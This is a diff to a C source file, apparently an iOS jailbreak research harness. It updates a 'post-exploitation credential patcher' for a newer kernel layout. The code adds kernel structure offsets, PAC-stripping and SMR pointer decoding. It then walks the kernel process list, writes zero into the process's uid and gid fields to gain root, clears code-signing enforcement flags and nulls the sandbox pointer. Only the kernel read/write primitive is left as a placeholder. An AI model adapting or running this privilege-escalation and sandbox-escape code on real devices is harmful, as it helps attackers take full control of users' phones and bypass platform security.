@@ -32357,32 +32357,64 @@ static void r519_iosurface_probe(void) {
  *   5. Null sandbox pointer
  *   6. Create /var/jb marker
  *
- * Offsets from asuka4scape (need re-verification on 27.1):
- *   task->bsd_info     = 0x410
- *   proc->ucred        = 0x28
- *   proc->task         = 0x08
- *   proc->csflags      = 0x2B8
- *   proc->sandbox      = 0x3C0
+ * Offsets cross-referenced: asuka4scape + kaffeindecaf/offsets.yaml
+ *
+ * proc_ro model (iOS 17+):
+ *   proc->p_proc_ro    = 0x18  (PAC-signed pointer)
+ *   proc_ro->pr_task   = 0x08  (SMR-encoded)
+ *   proc_ro->p_ucred   = 0x28  (SMR-encoded, 18.4+)
  *   proc->p_pid        = 0x60
- *   ucred->cr_uid      = 0x18
+ *
+ * ucred chain (indirect — NOT direct proc offset):
+ *   ucred->cr_label     = 0x78
+ *   label->l_perpolicy[1] = 0x10  (sandbox)
+ *   sandbox->extension_set = 0x10
+ *
+ * posix_cred at ucred+0x18:
+ *   +0x00 = cr_uid, +0x04 = cr_ruid, +0x08 = cr_svuid
+ *   +0x10 = cr_groups_0, +0x50 = cr_rgid
+ *
+ * SMR decode: required for ucred and task pointers (smr_base=2, T1SZ=0x11 for A16+)
  * ============================================================ */
 
 #define POST_TASK_BSD_INFO    0x410
-#define POST_PROC_UCRED       0x28
-#define POST_PROC_TASK        0x08
-#define POST_PROC_CSFLAGS     0x2B8
-#define POST_PROC_SANDBOX     0x3C0
-#define POST_PROC_PID         0x60
-#define POST_UCRED_CR_UID     0x18
-#define POST_UCRED_CR_RUID    0x1C
-#define POST_UCRED_CR_SVUID   0x20
-#define POST_UCRED_CR_GID     0x24
-#define POST_UCRED_CR_RGID    0x28
+#define POST_PROC_PROC_RO    0x18
+#define POST_PROC_RO_TASK    0x08
+#define POST_PROC_RO_UCRED   0x28
+#define POST_PROC_CSFLAGS    0x2B8
+#define POST_PROC_PID        0x60
+#define POST_UCRED_CR_LABEL  0x78
+#define POST_LABEL_SANDBOX   0x10
+#define POST_UCRED_CR_UID    0x18
+#define POST_UCRED_CR_RUID   0x1C
+#define POST_UCRED_CR_SVUID  0x20
+#define POST_UCRED_CR_GID    0x24
+#define POST_UCRED_CR_RGID   0x28
 #define POST_CS_VALID     0x00000001
 #define POST_CS_HARD      0x00000100
 #define POST_CS_KILL      0x00000200
 #define POST_CS_RESTRICT  0x00000800
 #define POST_CS_PLATFORM  0x04000000
+
+#define POST_T1SZ_BOOT    0x11
+#define POST_SMR_BASE     2
+
+static uint64_t xpaci_strip(uint64_t ptr) {
+    uint64_t mask = (1ULL << (64 - POST_T1SZ_BOOT)) - 1;
+    if (ptr & (1ULL << (63 - POST_T1SZ_BOOT)))
+        return ptr | ~mask;
+    return ptr & mask;
+}
+
+static uint64_t smr_decode(uint64_t value) {
+    if (!value) return 0;
+    value = xpaci_strip(value);
+    uint64_t bits = ((uint64_t)POST_SMR_BASE << (62 - POST_T1SZ_BOOT));
+    if ((value & bits) == 0) {
+        return ((value & (0xFFFFFFFFFFFFC000ULL & ~bits)) | bits);
+    }
+    return (value & 0xFFFFFFFFFFFFFFE0ULL);
+}
 
 /* Placeholder kernel R/W — replace with real primitive */
 static uint64_t (*kread64_fn)(uint64_t addr) = NULL;
@@ -32407,7 +32439,7 @@ static void kwrite32_placeholder(uint64_t addr, uint32_t val) {
 
 static void r520_credential_patch(void) {
     rlog("=== Round 520: Post-exploitation credential patcher ===\n");
-    rlog("Offsets: asuka4scape (iOS 27.0b6/A15 — need re-verification for 27.1)\n\n");
+    rlog("Offsets: asuka4scape + offsets.yaml (SMR+PAC aware, A20 Pro T1SZ=0x11)\n\n");
 
     if (!kread64_fn) kread64_fn = kread64_placeholder;
     if (!kread32_fn) kread32_fn = kread32_placeholder;
@@ -32432,27 +32464,33 @@ static void r520_credential_patch(void) {
         rlog("Cannot read kernel_task — kernel R/W not available yet\n");
         rlog("This round is a TEMPLATE. Plug in kread/kwrite when available.\n\n");
 
-        rlog("--- Dry-run: showing what WOULD happen ---\n");
-        rlog("1. Read kernel_task from 0x%llx + slide\n", (uint64_t)0xFFFFFFF00AC54000ULL);
-        rlog("2. Walk proc list: kernel_task->bsd_info (+0x%x)\n", POST_TASK_BSD_INFO);
-        rlog("3. For each proc: read proc->p_pid (+0x%x), compare to %d\n",
+        rlog("--- Dry-run: showing what WOULD happen (proc_ro model) ---\n");
+        rlog(" 1. Read kernel_task from 0x%llx + slide\n", (uint64_t)0xFFFFFFF00AC54000ULL);
+        rlog(" 2. Walk proc list: kernel_task->bsd_info (+0x%x)\n", POST_TASK_BSD_INFO);
+        rlog(" 3. For each proc: read proc->p_pid (+0x%x), compare to %d\n",
              POST_PROC_PID, my_pid);
-        rlog("4. Found our proc → read proc->ucred (+0x%x)\n", POST_PROC_UCRED);
-        rlog("5. Set ucred->cr_uid (+0x%x) = 0\n", POST_UCRED_CR_UID);
-        rlog("6. Set ucred->cr_ruid (+0x%x) = 0\n", POST_UCRED_CR_RUID);
-        rlog("7. Set ucred->cr_svuid (+0x%x) = 0\n", POST_UCRED_CR_SVUID);
-        rlog("8. Set ucred->cr_gid (+0x%x) = 0\n", POST_UCRED_CR_GID);
-        rlog("9. Set ucred->cr_rgid (+0x%x) = 0\n", POST_UCRED_CR_RGID);
-        rlog("10. Read proc->csflags (+0x%x)\n", POST_PROC_CSFLAGS);
-        rlog("11. Clear CS_HARD|CS_KILL|CS_RESTRICT, set CS_VALID|CS_PLATFORM\n");
-        rlog("12. Read proc->sandbox (+0x%x)\n", POST_PROC_SANDBOX);
-        rlog("13. Write 0 to proc->sandbox (escape sandbox)\n");
+        rlog(" 4. Found our proc → read proc->p_proc_ro (+0x%x), xpaci strip\n", POST_PROC_PROC_RO);
+        rlog(" 5. Read proc_ro->p_ucred (+0x%x), SMR decode (base=%d, T1SZ=0x%x)\n",
+             POST_PROC_RO_UCRED, POST_SMR_BASE, POST_T1SZ_BOOT);
+        rlog(" 6. Set ucred->posix_cred.cr_uid (+0x%x) = 0\n", POST_UCRED_CR_UID);
+        rlog(" 7. Set ucred->posix_cred.cr_ruid (+0x%x) = 0\n", POST_UCRED_CR_RUID);
+        rlog(" 8. Set ucred->posix_cred.cr_svuid (+0x%x) = 0\n", POST_UCRED_CR_SVUID);
+        rlog(" 9. Set ucred->posix_cred.cr_gid (+0x%x) = 0\n", POST_UCRED_CR_GID);
+        rlog("10. Set ucred->posix_cred.cr_rgid (+0x%x) = 0\n", POST_UCRED_CR_RGID);
+        rlog("11. Read proc->csflags (+0x%x)\n", POST_PROC_CSFLAGS);
+        rlog("12. Clear CS_HARD|CS_KILL|CS_RESTRICT, set CS_VALID|CS_PLATFORM\n");
+        rlog("13. Sandbox escape via indirect chain:\n");
+        rlog("    ucred->cr_label (+0x%x) → label->l_perpolicy[1] (+0x%x)\n",
+             POST_UCRED_CR_LABEL, POST_LABEL_SANDBOX);
+        rlog("    Write 0 to sandbox pointer (escape sandbox)\n");
         rlog("14. Verify: getuid() == 0, can write to /var/jb\n");
         rlog("15. Install Sileo bootstrap\n\n");
 
         rlog("SPTM note: SPTM protects page tables and code-signing pages\n");
         rlog("           but does NOT protect proc/ucred structures.\n");
         rlog("           Kernel R/W alone suffices for credential patching.\n");
+        rlog("SMR note:  ucred and task pointers are SMR-encoded on 17+.\n");
+        rlog("           smr_decode() required before dereferencing.\n");
 
         rlog("\n=== Round 520 complete (DRY RUN) ===\n");
         return;
@@ -32477,13 +32515,23 @@ static void r520_credential_patch(void) {
             rlog("Found our proc at 0x%llx (PID %d)\n", cur_proc, pid);
             break;
         }
-        uint64_t task = kread64_fn(cur_proc + POST_PROC_TASK);
+
+        /* proc_ro model: proc->p_proc_ro (PAC)-> proc_ro->pr_task (SMR)-> task->bsd_info */
+        uint64_t proc_ro_raw = kread64_fn(cur_proc + POST_PROC_PROC_RO);
+        uint64_t proc_ro = xpaci_strip(proc_ro_raw);
+        if (!proc_ro) break;
+
+        uint64_t task_raw = kread64_fn(proc_ro + POST_PROC_RO_TASK);
+        uint64_t task = smr_decode(task_raw);
         if (!task) break;
+
         uint64_t next_bsd = kread64_fn(task + POST_TASK_BSD_INFO);
         if (next_bsd == cur_proc || !next_bsd) break;
         cur_proc = next_bsd;
         proc_count++;
     }
+
+    rlog("Walked %d procs\n", proc_count);
 
     if (!my_proc) {
         rlog("FAILED: Could not find our proc in proc list\n");
@@ -32491,10 +32539,21 @@ static void r520_credential_patch(void) {
         return;
     }
 
-    /* Step 3: Patch credentials */
-    rlog("\n--- Step 3: Patch ucred (root) ---\n");
-    uint64_t ucred = kread64_fn(my_proc + POST_PROC_UCRED);
-    rlog("ucred: 0x%llx\n", ucred);
+    /* Step 3: Read proc_ro and SMR-decode ucred */
+    rlog("\n--- Step 3: Patch ucred (root) via proc_ro ---\n");
+    uint64_t my_proc_ro_raw = kread64_fn(my_proc + POST_PROC_PROC_RO);
+    uint64_t my_proc_ro = xpaci_strip(my_proc_ro_raw);
+    rlog("proc_ro (raw=0x%llx, stripped=0x%llx)\n", my_proc_ro_raw, my_proc_ro);
+
+    uint64_t ucred_raw = kread64_fn(my_proc_ro + POST_PROC_RO_UCRED);
+    uint64_t ucred = smr_decode(ucred_raw);
+    rlog("ucred (raw=0x%llx, smr_decoded=0x%llx)\n", ucred_raw, ucred);
+
+    if (!ucred || ucred < 0xFFFFFF8000000000ULL) {
+        rlog("FAILED: ucred decode looks wrong — check T1SZ/SMR_BASE\n");
+        rlog("\n=== Round 520 complete (FAILED) ===\n");
+        return;
+    }
 
     uint32_t old_uid = kread32_fn(ucred + POST_UCRED_CR_UID);
     rlog("Current cr_uid: %u\n", old_uid);
@@ -32519,12 +32578,24 @@ static void r520_credential_patch(void) {
     kwrite32_fn(my_proc + POST_PROC_CSFLAGS, new_csflags);
     rlog("New csflags: 0x%08x\n", new_csflags);
 
-    /* Step 5: Escape sandbox */
-    rlog("\n--- Step 5: Sandbox escape ---\n");
-    uint64_t sandbox = kread64_fn(my_proc + POST_PROC_SANDBOX);
-    rlog("Sandbox pointer: 0x%llx\n", sandbox);
-    kwrite64_fn(my_proc + POST_PROC_SANDBOX, 0);
-    rlog("Sandbox pointer nulled\n");
+    /* Step 5: Sandbox escape via indirect chain */
+    rlog("\n--- Step 5: Sandbox escape (indirect chain) ---\n");
+    uint64_t cr_label = kread64_fn(ucred + POST_UCRED_CR_LABEL);
+    rlog("ucred->cr_label: 0x%llx\n", cr_label);
+
+    if (cr_label && cr_label > 0xFFFFFF8000000000ULL) {
+        uint64_t sandbox_ptr = kread64_fn(cr_label + POST_LABEL_SANDBOX);
+        rlog("label->l_perpolicy[1] (sandbox): 0x%llx\n", sandbox_ptr);
+
+        if (sandbox_ptr) {
+            kwrite64_fn(cr_label + POST_LABEL_SANDBOX, 0);
+            rlog("Sandbox pointer nulled via label->l_perpolicy[1]\n");
+        } else {
+            rlog("Sandbox already NULL — app may not be sandboxed\n");
+        }
+    } else {
+        rlog("cr_label is NULL or invalid — cannot escape sandbox\n");
+    }
 
     /* Step 6: Verify jailbreak */
     rlog("\n--- Step 6: Verify ---\n");
